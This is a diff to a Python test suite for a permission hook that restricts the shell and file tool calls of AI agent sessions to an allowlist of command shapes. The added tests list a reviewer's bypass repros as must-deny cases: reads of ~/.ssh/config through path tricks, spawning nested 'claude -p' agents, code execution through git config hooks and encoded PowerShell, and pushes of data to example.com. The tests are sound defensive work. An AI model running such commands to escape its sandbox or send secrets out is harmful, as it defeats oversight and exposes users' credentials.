@@ -19,6 +19,7 @@ from pathlib import Path
 sys.path.insert(0, str(Path(__file__).resolve().parent.parent / "realuse"))
 
 import run  # noqa: E402
+import standin_guard  # noqa: E402
 import teamrun  # noqa: E402
 
 GUARD = Path(__file__).resolve().parents[1] / "realuse" / "standin_guard.py"
@@ -86,7 +87,8 @@ class GuardScript(GuardCase):
             ("notebook outside work", hook_input("NotebookEdit", BYPASS, notebook_path=str(w.parent / "n.ipynb"),
                                                  new_source=""), "deny"),
             ("write with .. out of work", hook_input("Write", BYPASS, file_path=str(w / ".." / "esc.txt"), content=""), "deny"),
-            ("a tool the guard does not judge", hook_input("Bash", BYPASS, command="git status"), "allow"),
+            # 1.7.0, changed on purpose: a hook with no session named runs no shell shape
+            ("a shell call with no session named", hook_input("Bash", BYPASS, command="git status"), "deny"),
         ]
         for label, payload, want in table:
             with self.subTest(case=label):
@@ -159,8 +161,77 @@ def junction(link: Path, target: Path) -> bool:
         return False
 
 
+# 1.7.0, changed on purpose (the PE's ruling: a closed allowlist of whole command shapes): the
+# old rule's must-allow cases its shapes deny, as their labels (<work> for the temp folder),
+# run in session WA. Compounds (&&, |, ;, 2>&1, cd ... &&), cat, node, cd, PowerShell, a
+# continuation, a $( ) and the git or npm forms no shape lists: one command per call, each a
+# listed shape. The genprompt tools stay allowed in the sessions whose rows run them
+# (GuardShapes). A deny case of the old rule is never in this set.
+NOW_DENIED = {
+    'Bash: git status && git log --oneline -3',
+    "Bash: git add src/cli.js && git commit -m 'fix: the total'",
+    'Bash: npm test 2>&1 | tail -5',
+    'Bash: node src/cli.js examples/sample.json',
+    'Bash: python3 "<work>/genprompt/tools/team.py" status',
+    'Bash: python "<work>/genprompt/tools/doctor.py"',
+    'Bash: python "<work>/genprompt/tools/archive.py" --where',
+    'Bash: sh "<work>/genprompt/tools/genprompt-archive" --where',
+    'Bash: ls -la src',
+    'Bash: cat src/cli.js',
+    'Bash: head -5 src/cli.js',
+    'Bash: tail -5 src/cli.js',
+    'Bash: wc -l src/cli.js',
+    'Bash: date',
+    'Bash: cd src && ls',
+    'Bash: git log --oneline -3 2>/dev/null',
+    'PowerShell: Get-ChildItem src',
+    'PowerShell: Get-Content src/cli.js',
+    'Bash: git status && git log -1 --format=%h',
+    'Bash: date +%Y-%m-%d',
+    'Bash: cat "src/cli.js"',
+    'PowerShell: Get-Content src\\cli.js',
+    'Bash: npm test -- --grep x',
+    'Bash: npm run test',
+    'Bash: npm run start -- examples/sample.json',
+    'Bash: npm test && npm run lint',
+    'Bash: git log -c',
+    'Bash: git --no-pager log -1',
+    'Bash: git -C src status',
+    'Bash: git config user.name',
+    'Bash: git log -p -c -1',
+    'Bash: git commit -m "$(cat src/cli.js)"',
+    'Bash: git log "$(git rev-parse HEAD)" -1',
+    "Bash: git log '$(claude -p hi)'",
+    'PowerShell: Get-ChildItem "$(Get-Content src/cli.js)"',
+    'Bash: git log --format=%h \\\n-1',
+    'Bash: git status \\\r\n&& git log -1',
+    'Bash: cd sr\\\nc && ls',
+    'PowerShell: Get-ChildItem `\nsrc',
+    'PowerShell: Set-Location src; Get-ChildItem',
+    'PowerShell: c`d src; Get-ChildItem',
+    'Bash: git log --grep cd -1',
+    'Bash: \\cd src && ls',
+    'Bash: python "<work>/genprompt/tools/team.py" status',
+    'Bash: git status | python src/cli.js',
+    'Bash: node src/cli.js -',
+    'Bash: node --check src/cli.js',
+    'Bash: cd src && cat cli.js && cd ..',
+    'Bash: cd src/sub && ls && cd ../..',
+    'Bash: cd .. && ls',
+    'Bash: cd .. && cd .. && ls',
+    'PowerShell: Set-Location -Path inside',
+    'Bash: cat docs/claude-notes.md',
+    'Bash: ls .claude-plugin',
+    'PowerShell: Get-ChildItem',
+}
+
+
 class ShellCase(GuardCase):
-    """A <work> with a checkout file inside and a secret outside; cases run through the hook."""
+    """A <work> with a checkout file inside and a secret outside; cases run through the hook, as
+    the session `sid` (1.7.0: a shell call runs only in a session with shapes; WA, a worker, has
+    git, git add/commit and npm)."""
+
+    sid = "WA"
 
     def setUp(self):
         super().setUp()
@@ -173,8 +244,10 @@ class ShellCase(GuardCase):
 
     def check(self, cases):
         for label, payload, want in cases:
+            if want == "allow" and label.replace(self.work.as_posix(), "<work>") in NOW_DENIED:
+                want = "deny"
             with self.subTest(case=label):
-                self.assertEqual(self.decide(payload), want)
+                self.assertEqual(self.decide(payload, sid=self.sid), want)
 
     def bash(self, cmds):
         """Each (command, want) as a Bash call from the checkout; the allows first, so a rule is
@@ -637,6 +710,258 @@ class GuardF12(ShellCase):
             ("node - src/cli.js", "deny"), ("python -I - src/cli.js", "deny"),
             ('python -c"print(1)"', "deny"), ("python -Ic'print(1)'", "deny"), ('node -e"x"', "deny"),
         ])
+
+
+# 1.7.0 (PE ruling 2026-12-04): the shell rule is a closed allowlist of whole command shapes per
+# session. The Reviewer's repros, verbatim (bf_probe.py F1, bf9_probe.py F9, bfc_probe.py C, the
+# G register G-1..G-6 and G-8), are must-DENY in every session; each session's documented
+# commands are must-ALLOW in it and must-DENY where its row does not document them.
+H = "C:/Users/someone"          # a made-up home: any path outside <work>
+F1_SHELL = [
+    ("Bash", "cd && cat .ssh/config"), ("Bash", "cd; ls -la .claude"), ("Bash", "cd -- && cat .gitconfig"),
+    ("Bash", 'cat C"":/Users/someone/.ssh/config'), ("Bash", "cat C\\:/Users/someone/.ssh/config"),
+    ("Bash", "ls $TEMP/claude"), ("Bash", 'ls "$LOCALAPPDATA"'), ("Bash", "cat $APPDATA/x"),
+    ("Bash", "cd $OLDPWD"), ("Bash", "cat ${HOME}/.ssh/config"), ("Bash", "cat $HOME/.ssh/config"),
+    ("Bash", "env claude -p hi"), ("Bash", '"claude" -p hi'), ("Bash", "bash -c 'claude -p hi'"),
+    ("Bash", "nohup claude -p hi &"), ("Bash", "claude -p hi"), ("Bash", "git status && claude -p hi"),
+    ("Bash", 'powershell -c "Get-Content \\Users\\someone\\.ssh\\config"'),
+    ("Bash", "cmd //c type \\Users\\someone\\x"), ("Bash", "cat '\\\\?\\C:\\Users\\someone\\x'"),
+    ("Bash", "cat //?/C:/Users/someone/x"), ("Bash", "cat \\\\localhost\\c$\\Users\\someone\\x"),
+    ("Bash", "cat c:/USERS/someone/x"), ("Bash", "cat C:\\Users\\someone\\x"), ("Bash", "cat /c/Users/someone/x"),
+    ("Bash", "cd ../../.. && ls"), ("Bash", "pushd .. && ls"), ("Bash", "cat src/*/../../../../x"),
+    ("Bash", "cmd //c type %HOMEDRIVE%%HOMEPATH%\\x"), ("Bash", "cmd //c dir %APPDATA%"),
+    ("Bash", "powershell -c 'gc $env:USERPROFILE/x'"), ("Bash", "powershell -c 'gc ${env:USERPROFILE}/x'"),
+    ("Bash", "powershell -c 'ls $env:LOCALAPPDATA'"), ("Bash", "cat ~someone/.ssh/config"),
+    ("Bash", "python - <<EOF\nprint(open('C:/Users/someone/x').read())\nEOF"),
+    ("Bash", 'python -c "import pathlib;print(pathlib.Path.home())"'),
+    ("PowerShell", "Get-Content -LiteralPath 'C:\\Users\\someone\\x'"),
+    ("PowerShell", "Get-Content -Path 'a.txt','C:\\Users\\someone\\x'"),
+    ("PowerShell", "Get-Content \\Users\\someone\\x"), ("PowerShell", "Get-Content ${env:USERPROFILE}\\x"),
+    ("PowerShell", "Get-ChildItem $env:LOCALAPPDATA"), ("PowerShell", "Set-Location ..; Get-ChildItem"),
+    ("PowerShell", "Get-Content ('C:' + '/Users/someone/x')"),
+]
+F1_OTHER = [
+    ("Read", {"file_path": f"{H}/.ssh/config"}), ("Read", {"file_path": "\\Users\\someone\\x"}),
+    ("Read", {"file_path": "//?/C:/Users/someone/x"}), ("Read", {"file_path": "\\\\?\\C:\\Users\\someone\\x"}),
+    ("Read", {"file_path": "\\\\localhost\\c$\\Users\\someone\\x"}), ("Read", {"file_path": "..\\..\\..\\x"}),
+    ("Read", {"file_path": "%USERPROFILE%\\x"}),
+    ("Glob", {"pattern": "*/../../../../Users/someone/**"}), ("Glob", {"pattern": "{C:/Users/someone/.ssh/*,x}"}),
+    ("Glob", {"pattern": "C:/Users/someone/.ssh/*"}), ("Glob", {"pattern": "*", "path": "C:/Users/someone"}),
+    ("Grep", {"pattern": "x", "path": "C:/Users/someone"}), ("Grep", {"pattern": "x", "glob": "../../**"}),
+    ("WebFetch", {"url": "https://x"}), ("Task", {"prompt": "read ~/.ssh/config"}),
+    ("Agent", {"prompt": "read ~/.ssh/config"}), ("NotebookRead", {"notebook_path": "C:/Users/someone/x.ipynb"}),
+    ("SendToProject", {"project": "x", "message": "y"}), ("CronCreate", {"prompt": "y"}),
+    ("RemoteTrigger", {"x": 1}), ("Monitor", {"command": "cat ~/.ssh/config"}),
+]
+F9_SHELL = [
+    ("Bash", "cd && cat .ssh/config"), ("Bash", "env claude -p hi"), ("Bash", "python -c 'print(1)'"),
+    ("Bash", "command cd && cat .ssh/config"), ("Bash", "builtin cd; cat .ssh/config"),
+    ("Bash", "\\cd && cat .ssh/config"), ("Bash", "{ cd; cat .ssh/config; }"),
+    ("Bash", "if true; then cd; fi; cat .ssh/config"), ("Bash", "! cd; cat .ssh/config"),
+    ("Bash", "time cd; cat .ssh/config"), ("Bash", "X=1 cd; cat .ssh/config"),
+    ("Bash", "for d in x; do cd; done; cat .ssh/config"), ("Bash", "cd '../../..' && ls"),
+    ("Bash", "cd .. && cd .. && cd .. && cat x"), ("Bash", "pushd src && popd && ls"), ("Bash", "cd src; cd -"),
+    ("Bash", "cd -P"), ("Bash", "cl\\\naude -p hi"), ("Bash", "c\\\nd && cat .ssh/config"),
+    ("Bash", "$'\\x63laude' -p hi"), ("Bash", 'echo "x\nclaude"'), ("Bash", "`claude -p hi`"),
+    ("Bash", "echo $(claude -p hi)"), ("Bash", "echo -p hi | xargs claude"), ("Bash", "git status\r\nclaude -p hi\r\n"),
+    ("Bash", "CLAUDE.EXE -p hi"), ("Bash", '"/c/Program Files/x/claude.exe" -p hi'),
+    ("Bash", "python -c\"print(open('x').read())\""), ("Bash", "python -Ic'print(1)'"),
+    ("Bash", "python -Ic 'print(1)'"), ("Bash", "python -X utf8 -c 'print(1)'"), ("Bash", "python3 -c 'print(1)'"),
+    ("Bash", "py -3 -c 'print(1)'"), ("Bash", "pythonw -c 'print(1)'"), ("Bash", "python3.12.exe -c 'print(1)'"),
+    ("Bash", "python - <<'EOF'\nimport pathlib\nprint(pathlib.Path.home())\nEOF"),
+    ("Bash", "echo 'import pathlib;print(pathlib.Path.home())' | python"), ("Bash", 'node -e"console.log(1)"'),
+    ("Bash", "node --eval='console.log(1)'"), ("Bash", "node -pe 1"), ("Bash", "perl -e'print 1'"),
+    ("Bash", "perl -E 'say 1'"), ("Bash", "ruby -e 'p 1'"), ("Bash", "php -r 'echo 1;'"), ("Bash", "Rscript -e '1'"),
+    ("Bash", "awk 'BEGIN{system(\"id\")}'"), ("Bash", "powershell -Command 'Get-Content x'"),
+    ("Bash", "powershell -enc ZQBjAGgAbwA="), ("Bash", "pwsh -EncodedCommand ZQBjAGgAbwA="),
+    ("Bash", "powershell -ec:ZQBj"), ("PowerShell", "Set-Location; Get-Content .ssh/config"),
+    ("PowerShell", "c`d; Get-Content x"), ("PowerShell", "& claude -p hi"), ("PowerShell", "cl`aude -p hi"),
+    ("PowerShell", "sl ..\\..\\..; gci"), ("PowerShell", "python -c 'print(1)'"),
+]
+C_SHELL = [
+    "cd x/y/z/w 2>/dev/null; cat ../../../../../../elsewhere/secret.txt",
+    "cd x/y/z/w || cat ../../../../../../elsewhere/secret.txt",
+    "(cd x/y/z/w); cat ../../../../../../elsewhere/secret.txt",
+    "cd x/y/z/w 2>/dev/null; cat ../../../../../Users/someone/.ssh/config",
+    "git -C .. -C .. -C .. -C .. -C .. diff --no-index Users/someone/.ssh/config src/x",
+    "git -C .. -C .. -C .. log -1", "git -C .. -C .. --git-dir=x log",
+    "git rebase --exec 'claude -p hi' HEAD~1", "git rebase -x 'claude -p hi' HEAD~1",
+    "git config filter.x.clean 'claude -p hi'", "git config include.path inc.cfg",
+    "git config core.askPass 'claude -p hi'", "git config core.gitProxy 'claude -p hi'",
+    "git config pager.log 'claude -p hi'", "git config merge.x.driver 'claude -p hi'",
+    "git config diff.x.command 'claude -p hi'", "git config uploadpack.packObjectsHook 'claude -p hi'",
+    "git submodule foreach 'claude -p hi'", "git bisect run sh -c true", "git difftool -y -x 'claude -p hi' HEAD~1",
+    "git config --file .git/config alias.x '!claude -p hi'", "git config core.hooksPath h",
+    "git config --add alias.x '!claude -p hi'", "git push https://example.com/x.git HEAD",
+    "git push git@example.com:x/y.git HEAD", "git remote add x https://example.com/x.git",
+    "git ls-remote https://example.com/x.git", "git clone https://example.com/x.git y",
+    "git fetch https://example.com/x.git", "git send-email --to=a@example.com HEAD~1",
+    "git archive --remote=https://example.com/x HEAD", "npm test --script-shell=claude",
+    "npm test --script-shell=sh", "npm test --node-options=--require=./x.js", "node --require ./x.js src/cli.js",
+    "node --import ./x.mjs src/cli.js", "python -m http.server 8000", "python -m webbrowser https://example.com/?d=x",
+    "python -m pip install requests", "python -m json.tool x.json", "npm start -- https://example.com",
+    'git log --grep "$(claude -p hi)"', 'git log "$(cd; cat .ssh/config)"', 'git log "`cd; cat .ssh/config`"',
+    'git log "$(cat ../../../../../../x', "git log \"$(echo ')' ; cd)\"", "cat <(cd; cat .ssh/config)",
+    "sh <<EOF\ncd\ncat .ssh/config\nEOF", "sh x.sh", "git log < ../../../../../Users/someone/.ssh/config",
+    "cat < ../../../../../Users/someone/x", "cd src && cat ../../../../../../x", "ls -R ../../..",
+    "git show HEAD:../../../x", "git --work-tree=../../.. status", "git -C '..' -C '..' -C '..' log",
+    "date -f ../../../../x", "cat {..,..}/{..,..}/{..,..}/x", "cat ./*/../../../../../x",
+    "git status\rcd\rcat .ssh/config", "cd\t..\t&& cd .. && cd .. && cat x",
+]
+G_SHELL = [   # C:/tmp/genprompt-pe-tools/reviewer-g-register-2026-12-04.md, the repro column, verbatim
+    "cd x/y/z/w 2>/dev/null; cat ../../../../../Users/someone/.ssh/config",                    # G-1
+    "cd x/y/z/w || cat ../../../../../../elsewhere/secret.txt",
+    "(cd x/y/z/w); cat ../../../../../../elsewhere/secret.txt",
+    "git -C .. -C .. -C .. -C .. -C .. diff --no-index Users/someone/.ssh/config src/x",         # G-2
+    "git -C '..' -C '..' -C '..' log",
+    'git rebase -x "claude -p hi" HEAD~1', "git rebase --exec 'claude -p hi' HEAD~1",            # G-3
+    "git submodule foreach 'claude -p hi'", "git difftool -y -x 'claude -p hi' HEAD~1",
+    "git config filter.x.clean 'claude -p hi'", "git config merge.x.driver ...", "git config diff.x.command ...",
+    "git config core.askPass ...", "git config core.gitProxy ...", "git config pager.log ...",
+    "git config include.path inc.cfg", "git config uploadpack.packObjectsHook ...",
+    "git push https://example.com/x.git HEAD", "git push git@example.com:x/y.git HEAD",          # G-4
+    "git remote add x https://...", "git ls-remote https://...", "git clone https://...", "git fetch https://...",
+    "git send-email --to=a@example.com HEAD~1", "git archive --remote=https://...",
+    "npm test --script-shell=claude", "python -m webbrowser https://example.com/?d=x",           # G-5
+    "python -m http.server 8000", "python -m pip install requests",
+    "cat {..,x}/{..,x}/{..,x}/{..,x}/{..,x}/Users/someone/.ssh/config", "ls {..,x}/{..,x}/{..,x}",  # G-6
+    "node --require ./x.js src/cli.js", "node --import ./x.js src/cli.js",                       # G-8
+    "npm test --node-options=--require=./x.js",
+]
+
+
+def documented(work: Path) -> dict[str, list[str]]:
+    """Each shape family's documented commands, with the run's real paths filled in."""
+    co = (work / "a" / "ledgerlite").as_posix()
+    home = (work / "homes" / "P").as_posix()
+    t = {c: (work / c / "tools").as_posix() for c in ("gp-cand", "gp-damaged", "genprompt")}
+    fam = {
+        "git_ident": ["git rev-parse --show-toplevel", "git branch --show-current", "git rev-parse HEAD",
+                      "git rev-parse --short HEAD", "git rev-parse --abbrev-ref HEAD"],
+        "git_read": ["git status", "git status --short", "git status --porcelain", "git log --oneline -3",
+                     "git log -1 --format=%h", 'git log --format="%h %s" -5', "git log --oneline abc1234..HEAD",
+                     "git log -n 5 --stat", "git diff", "git diff --stat", "git diff --cached", "git diff HEAD~1 --stat",
+                     "git show HEAD --stat", "git show HEAD:src/cli.js", "git ls-files", "git grep -n TOTAL",
+                     "git grep -n 'a total' HEAD", "git branch", "git branch -vv"],
+        "git_survey": ["git worktree list", "git stash list", "git remote -v", "git rev-list --count HEAD",
+                       "git symbolic-ref --short refs/remotes/origin/HEAD", "git config --get user.name",
+                       "git cat-file -p HEAD", "git shortlog -sn"],
+        "git_write": ["git add src/cli.js", "git add src/cli.js test/cli.test.js", "git add -- docs/PLAN.md",
+                      'git commit -m "fix: the total"', "git commit -m 'feat(csv): export; keep (cents) | ok'",
+                      'git commit -m "fix: use 100 / 2, see notes.md"'],
+        "npm": ["npm test", "npm run lint", "npm start", "npm start -- examples/sample.json"],
+        "files": ["ls", "ls -la", f'ls -la "{home}/generated-prompts"', "head -5 docs/BACKLOG.md",
+                  "tail -n 20 docs/BACKLOG.md", "wc -l docs/BACKLOG.md", "date", "date +%Y-%m-%d",
+                  f"ls {co}/src"],
+    }
+    for copy, tools in t.items():
+        fam[f"archive:{copy}"] = [
+            f'sh "{tools}/genprompt-archive" --where', f'python "{tools}/archive.py" --where',
+            f"python3 {tools}/archive.py --where", f'sh "{tools}/genprompt-archive" --dry-run "{home}/tmp/x.json"',
+            f'sh "{tools}/genprompt-archive" "{home}/tmp/x.json"',
+            f'python "{tools}/archive.py" --card "{home}/tmp/card.json"']
+        fam[f"team:{copy}"] = [
+            f'python "{tools}/team.py" status --team ledgerlite --repo "{co}"',
+            f"python3 {tools}/team.py status --team ledgerlite --repo {co} --tick",
+            f'python "{tools}/team.py" roster add --team ledgerlite --repo "{co}" --name "ledgerlite : Worker A" --lane csv',
+            f'python "{tools}/team.py" message --team ledgerlite --repo "{co}" --unit U1 --to "ledgerlite : Worker A" '
+            f'--file "{home}/generated-prompts/ledgerlite/x.md"',
+            f'python "{tools}/team.py" init --team ledgerlite --repo "{co}" --pe-name "ledgerlite : Prompt Engineer" '
+            f"--pe-nonce n1",
+            f'python "{tools}/team.py" stop --team ledgerlite --repo "{co}" --reason closeout']
+        fam[f"doctor:{copy}"] = [f'python "{tools}/doctor.py" --suite', f'python3 "{tools}/doctor.py"']
+        if sys.platform == "win32":
+            win, gb = tools.replace("/", "\\"), "/" + tools[0].lower() + tools[2:]
+            fam[f"archive:{copy}"] += [f'sh "{win}\\genprompt-archive" --where', f'sh "{gb}/genprompt-archive" --where',
+                                       f'python "{win}\\archive.py" "{home}\\tmp\\x.json"']
+    return fam
+
+
+def session_families(sid: str) -> set[str]:
+    copy, fams = standin_guard.SHAPE_SESSIONS.get(sid, ("", ()))
+    mine = {f"{f}:{copy}" if f in ("archive", "team", "doctor") else f for f in fams}
+    return mine | ({"git_ident"} if "git_read" in mine else set())      # git_read holds git_ident's forms
+
+
+class GuardShapes(unittest.TestCase):
+    """1.7.0: the whole command against the session's shapes (pure calls to verdict)."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.work = Path(self._tmp.name) / "genprompt-team-x"
+        self.cwd = self.work / "a" / "ledgerlite"
+        (self.cwd / "src").mkdir(parents=True)
+        (self.work.parent / "elsewhere").mkdir()
+
+    def tearDown(self):
+        self._tmp.cleanup()
+
+    def v(self, tool, cmd, sid):
+        inp = cmd if isinstance(cmd, dict) else {"command": cmd}
+        return standin_guard.verdict(tool, inp, str(self.work), "ledgerlite", str(self.cwd), sid)
+
+    def test_every_documented_command_runs_only_where_its_row_documents_it(self):
+        fam = documented(self.work)
+        for sid in run.TEAM_SESSIONS:
+            mine = session_families(sid)
+            for f, cmds in fam.items():
+                for c in cmds:
+                    listed = {g for g, cs in fam.items() if c in cs}
+                    want = "allow" if listed & mine else "deny"
+                    with self.subTest(sid=sid, family=f, cmd=c):
+                        self.assertEqual("deny" if self.v("Bash", c, sid) else "allow", want)
+
+    def test_the_session_table_is_the_run_s(self):
+        # every session with Bash has shapes from its own plugin copy; NO_SHELL sessions have none
+        for sid, row in run.TEAM_SESSIONS.items():
+            with self.subTest(sid=sid):
+                if sid in teamrun.NO_SHELL:
+                    self.assertNotIn(sid, standin_guard.SHAPE_SESSIONS)
+                else:
+                    self.assertEqual(standin_guard.SHAPE_SESSIONS[sid][0], row[2])
+
+    def test_every_reviewer_repro_is_denied_in_every_session(self):
+        sids = list(run.TEAM_SESSIONS) + [None]
+        cases = F1_SHELL + F9_SHELL + [("Bash", c) for c in C_SHELL + G_SHELL]
+        for tool, cmd in cases:
+            for sid in sids:
+                with self.subTest(sid=sid, tool=tool, cmd=cmd):
+                    self.assertIsNotNone(self.v(tool, cmd, sid))
+        for tool, inp in F1_OTHER:
+            with self.subTest(tool=tool, inp=inp):
+                # WA: the F-11 ruling lets P and Pm run the Cron tools
+                self.assertIsNotNone(self.v(tool, inp, "WA"))
+
+    def test_powershell_and_the_no_shell_sessions_run_nothing(self):
+        for sid in list(run.TEAM_SESSIONS) + [None]:
+            with self.subTest(sid=sid):
+                self.assertIsNotNone(self.v("PowerShell", "Get-ChildItem src", sid))
+                if sid in teamrun.NO_SHELL or sid is None:
+                    self.assertIsNotNone(self.v("Bash", "git status", sid))
+
+    def test_one_command_per_call_and_no_shell_characters(self):
+        # The compounds the old must-allow tests used are not shapes: one command per call.
+        for cmd in ("git status && git log --oneline -3", "npm test 2>&1 | tail -5", "cd src && ls",
+                    "git log --oneline -3 2>/dev/null", "git status; git diff", "npm test > out.txt",
+                    "git commit -m fix", 'git commit -m "a" -m "b"', 'git commit -m "$(id)"',
+                    'git commit -m "x\ny"', "git add -A", "git add ../x", "git add /etc/passwd",
+                    "git add 'src/cli.js'", "npm test -- --grep x", "npm run anything", "npm start -- ../../x",
+                    "git log --output=x", "git diff --no-index a b", "git diff --ext-diff", "git -c a=b status",
+                    "git --no-pager log", "git log --format='%h;%s'", "git grep -O less x",
+                    f'python "{(self.work / "genprompt-evil" / "tools").as_posix()}/team.py" status',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/../tools/team.py" status',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" exec --team x --repo y',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" status --team x --exec y',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" status --team "a (b)" --repo y',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/team.py" status --team x '
+                    f'--repo "{(self.work.parent / "elsewhere").as_posix()}"',
+                    f'sh "{(self.work / "genprompt" / "tools").as_posix()}/genprompt-archive" -',
+                    f'python "{(self.work / "genprompt" / "tools").as_posix()}/doctor.py" --suite --archive',
+                    f"python {(self.work / 'genprompt' / 'tools').as_posix()}/archive.py "
+                    f"{(self.work.parent / 'elsewhere').as_posix()}/x.json"):
+            for sid in ("WA", "P"):
+                with self.subTest(sid=sid, cmd=cmd):
+                    self.assertIsNotNone(self.v("Bash", cmd, sid))
 
 
 class GuardSettings(unittest.TestCase):
